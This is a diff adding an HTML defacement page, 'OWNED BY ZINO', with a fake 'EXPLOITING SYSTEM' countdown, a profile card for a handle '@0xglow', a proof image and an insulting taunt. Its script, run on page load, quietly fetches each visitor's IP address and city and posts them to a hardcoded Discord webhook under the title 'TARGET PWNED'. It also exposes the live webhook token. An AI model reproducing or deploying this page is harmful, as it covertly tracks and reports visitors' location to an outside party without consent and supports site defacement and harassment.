@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EMULATION SYSTEM | OWNED</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; cursor: crosshair; }
+        body, html { 
+            width: 100%; height: 100%; 
+            background-color: #02050a; 
+            color: #e0f0ff; 
+            font-family: 'Courier New', monospace; 
+            overflow: hidden; 
+        }
+
+        #spider-web { position: fixed; inset: 0; width: 100%; height: 100%; z-index: 1; pointer-events: none; }
+        #gate { position: fixed; inset: 0; z-index: 9999; background: #02050a; display: flex; flex-direction: column; justify-content: center; align-items: center; }
+        #content-layer { position: relative; z-index: 10; width: 100%; height: 100vh; display: none; }
+
+        .glitch { 
+            position: relative; color: #fff; 
+            text-shadow: 2px 0 #00ffff, -2px 0 #ffffff; 
+            animation: glitch-anim 2s infinite; text-align: center;
+        }
+        @keyframes glitch-anim { 0%, 100% { text-shadow: 2px 0 #00ffff, -2px 0 #ffffff; } 50% { text-shadow: -2px 0 #00ffff, 2px 0 #ffffff; } }
+
+        .main-header { position: absolute; top: 15%; left: 50%; transform: translate(-50%, -50%); text-align: center; width: 100%; }
+        
+        /* حاوية الشخص الواحد والأسهم */
+        .target-container {
+            position: absolute; top: 55%; left: 50%;
+            transform: translate(-50%, -50%);
+            display: flex; flex-direction: column; align-items: center;
+            width: 100%;
+        }
+
+        .profile-card { 
+            text-align: center; background: rgba(10, 10, 15, 0.9); 
+            backdrop-filter: blur(10px); padding: 25px; 
+            border-radius: 15px; width: 280px; 
+            border: 1px solid rgba(0, 255, 255, 0.3);
+            box-shadow: 0 0 30px rgba(0, 255, 255, 0.2);
+            z-index: 20;
+        }
+
+        .avatar { width: 140px; height: 140px; border-radius: 50%; border: 3px solid #fff; margin-bottom: 10px; object-fit: cover; }
+
+        /* السهم والنص السفلي */
+        .arrow { font-size: 2rem; color: #00ffff; margin: 10px 0; animation: bounce 1s infinite; }
+        @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(5px); } }
+
+        /* الصورة التي أرفقتها */
+        .proof-img {
+            width: 320px; border: 1px solid #ff0000; 
+            box-shadow: 0 0 15px rgba(255, 0, 0, 0.5);
+            border-radius: 5px;
+        }
+
+        .fuck-u-text {
+            color: #ff0000; font-size: 1.8rem; font-weight: bold;
+            margin-top: 10px; text-transform: uppercase;
+            text-shadow: 0 0 10px #ff0000;
+        }
+
+        #info-box { position: absolute; top: 30px; left: 30px; border: 1px solid rgba(0, 255, 255, 0.4); padding: 15px; background: rgba(2, 5, 10, 0.8); border-radius: 8px; width: 280px; font-size: 0.8rem; }
+    </style>
+</head>
+<body>
+
+    <audio id="bg-audio" loop><source src="1.mp3" type="audio/mpeg"></audio>
+
+    <div id="gate">
+        <h1 class="glitch">OWNED BY ZINO</h1>
+        <p id="timer-text" style="margin-top: 20px; color: #00ffff;">[ EXPLOITING SYSTEM... 4s ]</p>
+    </div>
+
+    <canvas id="spider-web"></canvas>
+
+    <div id="content-layer">
+        <div id="info-box">
+            <div style="border-bottom: 1px solid #00ffff; margin-bottom: 5px;">> TRACING_SESSION</div>
+            <div>IP: <span id="ip" style="color:#fff">...</span></div>
+            <div>LOC: <span id="city" style="color:#fff">...</span></div>
+        </div>
+
+        <div class="main-header">
+            <h1 class="glitch" style="font-size: 3rem;">SYSTEM COMPROMISED</h1>
+        </div>
+
+        <div class="target-container">
+            <!-- كرت Zino -->
+            <div class="profile-card">
+                <img src="zinoo.png" class="avatar">
+                <div style="font-size: 1.8rem; font-weight: bold;">zino</div>
+                <div style="color: #00ffff; font-size: 1rem;">@0xglow</div>
+            </div>
+
+            <!-- السهم الأول -->
+            <div class="arrow">⬇</div>
+
+            <!-- الصورة المرفقة -->
+            <img src="image_baecd4.png" class="proof-img">
+
+            <!-- السهم الثاني والنص -->
+            <div class="arrow">⬇</div>
+            <div class="fuck-u-text">fuck u haha</div>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1494372951351627776/CWTfECALX96vPblt_ZuvV7H6FQV9s9g3FTrLLSnlUgny0lcZJKjfYwBc7SBqp9Dc1BMC";
+        
+        let timeLeft = 4;
+        const countdown = setInterval(() => {
+            timeLeft--;
+            if (timeLeft > 0) document.getElementById('timer-text').innerText = `[ EXPLOITING SYSTEM... ${timeLeft}s ]`;
+            else { clearInterval(countdown); reveal(); }
+        }, 1000);
+
+        function reveal() {
+            document.getElementById('gate').style.display = 'none';
+            document.getElementById('content-layer').style.display = 'block';
+            const audio = document.getElementById('bg-audio');
+            audio.play().catch(() => { document.addEventListener('click', () => audio.play(), { once: true }); });
+            initTracking();
+        }
+
+        async function initTracking() {
+            try {
+                const res = await fetch('https://ipwho.is/');
+                const d = await res.json();
+                document.getElementById('ip').innerText = d.ip;
+                document.getElementById('city').innerText = d.city;
+                fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ embeds: [{ title: "🎯 TARGET PWNED", color: 16711680, fields: [{ name: "IP", value: d.ip }, { name: "City", value: d.city }] }] })
+                });
+            } catch (e) {}
+        }
+
+        // سكريبت الشبكة المبسط
+        const canvas = document.getElementById('spider-web');
+        const ctx = canvas.getContext('2d');
+        let w, h, dots = [];
+        function resize() { w = canvas.width = window.innerWidth; h = canvas.height = window.innerHeight; }
+        window.addEventListener('resize', resize); resize();
+        for(let i=0; i<60; i++) dots.push({x: Math.random()*w, y: Math.random()*h, vx: Math.random()-0.5, vy: Math.random()-0.5});
+        function animate() {
+            ctx.clearRect(0, 0, w, h);
+            dots.forEach((d, i) => {
+                d.x += d.vx; d.y += d.vy;
+                if(d.x<0 || d.x>w) d.vx *= -1; if(d.y<0 || d.y>h) d.vy *= -1;
+                ctx.fillStyle = "#00ffff"; ctx.fillRect(d.x, d.y, 2, 2);
+                for(let j=i+1; j<dots.length; j++) {
+                    let dist = Math.sqrt((d.x-dots[j].x)**2 + (d.y-dots[j].y)**2);
+                    if(dist < 100) {
+                        ctx.strokeStyle = `rgba(0, 255, 255, ${1 - dist/100})`;
+                        ctx.beginPath(); ctx.moveTo(d.x, d.y); ctx.lineTo(dots[j].x, dots[j].y); ctx.stroke();
+                    }
+                }
+            });
+            requestAnimationFrame(animate);
+        }
+        animate();
+    </script>
+</body>
+</html>
